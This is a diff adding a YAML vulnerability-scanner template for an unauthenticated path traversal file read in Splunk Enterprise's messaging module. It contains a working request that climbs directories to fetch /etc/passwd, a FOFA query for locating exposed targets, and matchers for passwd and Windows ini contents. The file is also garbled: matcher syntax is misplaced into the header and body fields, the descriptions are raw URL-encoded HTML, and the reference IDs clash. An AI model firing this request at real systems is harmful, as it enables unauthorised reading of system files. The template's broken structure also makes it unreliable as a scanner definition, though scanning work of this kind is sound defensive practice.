@@ -1,0 +1,89 @@
+Id:
+VulnIde: 'vuln-Tss-6463'
+Name: 'Splunk Enterprise messaging 任意文件读取漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/en-US/modules/messaging/C:../C:../C:../C:../C:../C:../C:../C:../C:../C:../etc/passwd'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (X11; CrOS x86_64 14541.0.0) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/109.0.0.0 Safari/537.36
+      matchers-condition: and
+      matchers: 
+    PostData: |-
+      - type: word
+      part: body
+      words:
+      - 'root:'
+      - '; for 16-bit app support'
+      - type: status
+      status:
+      - 200%3C/pre%3E%3Cp data-lake-id="u07ca350c" id="u07ca350c"%3E
+      %3Cimg src="/ueditor/php/upload/image/20240716/1721100778787303.png" title="Splunk Enterprise messaging 任意文件读取漏洞" alt="1720419354670-57549de5-3e4f-4817-960c-7b1f3b547072.png"%3E%3C/img%3E
+      %3C/p%3E
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Splunk Enterprise messaging 任意文件读取漏洞
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E%3Ch3 data-lake-id="SHcZY" id="SHcZY"%3E%3Cspan data-lake-id="u0cf798b2" id="u0cf798b2" style="color: rgb(51, 51, 51)"%3E0x01 漏洞描述%3C/span%3E%3C/h3%3E%3Cp data-lake-id="u30f4510f" id="u30f4510f"%3E%3Cspan data-lake-id="u5a8d4b33" id="u5a8d4b33" class="lake-fontsize-12" style="color: rgb(51, 51, 51)"%3ESplunk Enterprise messaging接口存在任意文件读取漏洞，未经身份验证攻击者可通过该漏洞读取系统重要文件（如数据库配置文件、系统配置文件）等等 %3C/span%3E%3C/p%3E%3Ch3 data-lake-id="oi7Nn" id="oi7Nn"%3E%3Cspan data-lake-id="u76a6429e" id="u76a6429e" style="color: rgb(51, 51, 51)"%3E0x02 漏洞环境%3C/span%3E%3C/h3%3E%3Cp data-lake-id="u0d656572" id="u0d656572"%3E%3Cspan data-lake-id="ufd057bd5" id="ufd057bd5" class="lake-fontsize-12" style="color: rgb(51, 51, 51)"%3EFOFA语法：app="splunk-Enterprise"%3C/span%3E%3C/p%3E%3Cp data-lake-id="uc4660cf1" id="uc4660cf1"%3E
+  %3Cimg src="/ueditor/php/upload/image/20240716/1721100778846430.png" title="Splunk Enterprise messaging 任意文件读取漏洞" alt="1720420928668-dde1014b-1019-4ee5-a6c6-9e1c0f08faa9.png"%3E%3C/img%3E
+  
+  【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+  【语料来源】xsssql（xsssql/aid-14383）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=114383
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Splunk Enterprise messaging 任意文件读取漏洞
+    Description: |
+      【语料描述】Splunk Enterprise messaging 任意文件读取漏洞
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E%3Ch3 data-lake-id="SHcZY" id="SHcZY"%3E%3Cspan data-lake-id="u0cf798b2" id="u0cf798b2" style="color: rgb(51, 51, 51)"%3E0x01 漏洞描述%3C/span%3E%3C/h3%3E%3Cp data-lake-id="u30f4510f" id="u30f4510f"%3E%3Cspan data-lake-id="u5a8d4b33" id="u5a8d4b33" class="lake-fontsize-12" style="color: rgb(51, 51, 51)"%3ESplunk Enterprise messaging接口存在任意文件读取漏洞，未经身份验证攻击者可通过该漏洞读取系统重要文件（如数据库配置文件、系统配置文件）等等 %3C/span%3E%3C/p%3E%3Ch3 data-lake-id="oi7Nn" id="oi7Nn"%3E%3Cspan data-lake-id="u76a6429e" id="u76a6429e" style="color: rgb(51, 51, 51)"%3E0x02 漏洞环境%3C/span%3E%3C/h3%3E%3Cp data-lake-id="u0d656572" id="u0d656572"%3E%3Cspan data-lake-id="ufd057bd5" id="ufd057bd5" class="lake-fontsize-12" style="color: rgb(51, 51, 51)"%3EFOFA语法：app="splunk-Enterprise"%3C/span%3E%3C/p%3E%3Cp data-lake-id="uc4660cf1" id="uc4660cf1"%3E
+      %3Cimg src="/ueditor/php/upload/image/20240716/1721100778846430.png" title="Splunk Enterprise messaging 任意文件读取漏洞" alt="1720420928668-dde1014b-1019-4ee5-a6c6-9e1c0f08faa9.png"%3E%3C/img%3E
+      
+      【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+      【语料来源】xsssql（xsssql/aid-14383）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-14383)
+    Description: |
+      [Corpus] Arbitrary File Read / Path Traversal in the component described by the article (aid-14383). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
